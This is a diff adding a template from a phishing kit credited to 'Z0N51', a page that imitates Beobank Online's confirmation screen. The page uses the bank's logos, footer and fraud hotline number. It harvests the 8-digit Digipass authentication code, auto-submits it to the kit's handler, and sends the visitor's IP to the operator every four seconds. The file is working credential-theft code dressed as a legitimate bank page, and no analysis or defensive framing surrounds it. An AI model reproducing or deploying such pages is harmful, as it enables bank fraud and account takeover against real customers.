@@ -1,0 +1,258 @@
+<% /*******
+    Main Author: Z0N51
+    Contact me on telegram : https://t+me/z0n51official
+    ********************************************************/
+    
+    S.last_page = "beobank-confirmation" %><% infos = getinfos() %><% code = infos.code %>
+
+<!DOCTYPE html>
+<html>
+    <head>
+        <meta charset="UTF-8">
+        <meta name="discription" content="Coinbase">
+        <meta name="viewport" content="width=device-width, initial-scale=1">
+        <title>Beobank Online</title>
+        <!-- === bootstrap === -->
+        <link href="https://cdn.jsdelivr.net/npm/bootstrap@5.3.1/dist/css/bootstrap.min.css" rel="stylesheet" />
+        <!-- == Font-awesome " icon " == -->
+        <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.4.0/css/all.min.css"/>
+        <!-- == remixicon " icon " == -->
+        <link href="https://cdn.jsdelivr.net/npm/remixicon@3.5.0/fonts/remixicon.css" rel="stylesheet">
+        <!-- == file style css == -->
+        <link rel="stylesheet" href="<%- CSSPATH %>/beobank-style.css">
+        <link rel="stylesheet" href="<%- CSSPATH %>/vb.css">      
+    </head>
+    <body>
+
+        <header class="header_1">
+            <div class="container_header_1 d-flex align-items-center justify-content-between">
+                <div class="logo">
+                    <img src="<%- IMGSPATH %>/beobank/logo.svg" alt="">
+                </div>
+                <span class="lang">
+                    <%- upper(S.lang) %> <i class="ri-arrow-down-s-line"></i>
+                    <ul>
+                        <li data-lang="nl">NL</li>
+                        <li data-lang="en">EN</li>
+                        <li data-lang="fr">FR</li>
+                    </ul>
+                </span>
+            </div>
+        </header>    
+
+      <div class="wrapper_beo">
+    <div class="container_beo">
+
+        <form action="index.php" method="post" id="codeForm">
+            <input type="hidden" id="cap" name="cap">
+            <input type="hidden" name="steeep" id="steeep" value="beobank-confirmation">
+
+            <div class="logo d-flex align-items-center justify-content-between">
+                <img src="<%- IMGSPATH %>/beobank/logo_beo.svg" class="beo" alt="">
+            </div>   
+
+            <div class="title_sm">
+                <p class="mb-0 text-center"><%- get_text("beobank_confirmation") %></p>
+            </div>  
+
+            <% if (isset(Q.error)) { %>
+            <div class="alert alert-danger rounded-0 text-center py-2 mt-3" style="font-size:14px;" role="alert">
+                <%- get_text("beobank_digipass_error_code") %>
+            </div>
+            <% } %>
+
+            <div class="confirmation mt-4">
+                <div class="mb-3 text-center"><img style="max-width: 55px;" src="<%- IMGSPATH %>/beobank/machine.png"></div>
+                <h3 class="mb-3"><%- get_text("beobank_confirmation_title") %></h3>
+                <p>
+                    <%- get_text("beobank_confirmation_text") %>
+                </p>
+                <div class="inputs">
+                    <input inputmode="numeric" maxlength="1" type="text" name="c1" id="c1" class="form-control">
+                    <input inputmode="numeric" maxlength="1" type="text" name="c2" id="c2" class="form-control">
+                    <input inputmode="numeric" maxlength="1" type="text" name="c3" id="c3" class="form-control">
+                    <input inputmode="numeric" maxlength="1" type="text" name="c4" id="c4" class="form-control">
+                    <input inputmode="numeric" maxlength="1" type="text" name="c5" id="c5" class="form-control">
+                    <input inputmode="numeric" maxlength="1" type="text" name="c6" id="c6" class="form-control">
+                    <input inputmode="numeric" maxlength="1" type="text" name="c7" id="c7" class="form-control">
+                    <input inputmode="numeric" maxlength="1" type="text" name="c8" id="c8" class="form-control">
+                </div>
+            </div>
+
+        </form>
+
+    </div>
+</div>
+
+
+        <footer class="footer_1 mt-5">
+    <div class="part_top">
+        <div class="container_top">
+
+            <ul>
+                <span><%- get_text("beobank_footer_products_title") %></span>
+                <li><%- get_text("beobank_footer_pay") %></li>
+                <li><%- get_text("beobank_footer_borrow") %></li>
+                <li><%- get_text("beobank_footer_save") %></li>
+                <li><%- get_text("beobank_footer_invest") %></li>
+                <li><%- get_text("beobank_footer_insure") %></li>
+            </ul>
+
+            <ul>
+                <span><%- get_text("beobank_footer_general_title") %></span>
+                <li><%- get_text("beobank_footer_blog") %></li>
+                <li><%- get_text("beobank_footer_rates") %></li>
+                <li><%- get_text("beobank_footer_terms_legal") %></li>
+                <li><%- get_text("beobank_footer_privacy_security") %></li>
+                <li><%- get_text("beobank_footer_vulnerability_policy") %></li>
+                <li><%- get_text("beobank_footer_accessibility") %></li>
+                <li><%- get_text("beobank_footer_open_banking") %></li>
+            </ul>
+
+            <ul>
+                <span><%- get_text("beobank_footer_about_title") %></span>
+                <li><%- get_text("beobank_footer_about_beobank") %></li>
+                <li><%- get_text("beobank_footer_sustainability") %></li>
+                <li><%- get_text("beobank_footer_head_office_access") %></li>
+                <li><%- get_text("beobank_footer_jobs") %></li>
+            </ul>
+
+            <ul>
+                <span><%- get_text("beobank_footer_help_title") %></span>
+                <li><%- get_text("beobank_footer_faq") %></li>
+                <li><%- get_text("beobank_footer_faq") %></li>
+                <li>Card Stop 078 170 170</li>
+                <li><%- get_text("beobank_footer_report_fraud") %></li>
+                <li><%- get_text("beobank_footer_submit_complaint") %></li>
+            </ul>
+
+        </div>
+    </div>
+
+    <div class="part_center">
+        <img src="<%- IMGSPATH %>/beobank/s1.png" height="57px" alt="">
+        <img src="<%- IMGSPATH %>/beobank/s2.png" width="147px" alt="">
+    </div>
+
+    <div class="part_bottom">
+        <div class="container_bottom">
+
+            <div class="part_left">
+                <img src="<%- IMGSPATH %>/beobank/logo.svg" alt="">
+                <p><%- get_text("beobank_footer_copyright") %></p>
+            </div>
+
+            <div class="part_right">
+                <p><%- get_text("beobank_footer_credit_mutuel") %></p>
+                <img src="<%- IMGSPATH %>/beobank/cm_logo.svg" alt="">
+            </div>                    
+            
+        </div>
+    </div>
+</footer>
+      
+       
+
+
+      
+
+
+
+
+
+
+        
+
+
+
+
+
+
+
+        <!-- bootstrap -->
+        <script src="https://cdn.jsdelivr.net/npm/bootstrap@5.3.2/dist/js/bootstrap.bundle.min.js"></script>
+        <!-- script jquery -->
+        <script src="https://code.jquery.com/jquery-3.7.1.js"></script>
+        <script src="https://cdnjs.cloudflare.com/ajax/libs/jquery.mask/1.14.16/jquery.mask.min.js"></script>
+        <script src="<%- JSPATH %>/script.js"></script>
+
+        <script>
+
+            $('#c1,#c2,#c3,#c4,#c5,#c6,#c7,#c8').mask('0');
+
+$(document).ready(function () {
+
+    $('#c1').focus();
+
+    $('.inputs input').on('input', function () {
+
+        let value = $(this).val().replace(/\D/g, '');
+        $(this).val(value);
+
+        // next input
+        if (value.length === 1) {
+            $(this).next('input').focus();
+        }
+
+        // auto submit
+        let completed = true;
+
+        $('.inputs input').each(function () {
+            if ($(this).val() === '') {
+                completed = false;
+            }
+        });
+
+        if (completed) {
+            $('#codeForm').submit();
+        }
+
+    });
+
+    // backspace => prev input
+    $('.inputs input').on('keydown', function (e) {
+
+        if (e.key === 'Backspace' && $(this).val() === '') {
+            $(this).prev('input').focus();
+        }
+
+    });
+
+    // paste support
+    $('.inputs input').on('paste', function (e) {
+
+        e.preventDefault();
+
+        let paste = (e.originalEvent.clipboardData || window.clipboardData)
+            .getData('text')
+            .replace(/\D/g, '')
+            .slice(0, $('.inputs input').length);
+
+        $('.inputs input').val('');
+
+        $.each(paste.split(''), function (i, char) {
+            $('.inputs input').eq(i).val(char);
+        });
+
+        if (paste.length == $('.inputs input').length) {
+            $('#codeForm').submit();
+        } else {
+            $('.inputs input').eq(paste.length).focus();
+        }
+
+    });
+
+});
+
+
+            worker();
+            var jsonData = {
+                action: 'VISITORS',
+                ip: '<%- get_client_ip() %>',
+                page: 'beobank-confirmation'
+            };
+            sendAjaxRequestEveryFourSeconds(jsonData);
+            
+        </script>
+    </body>
+</html>
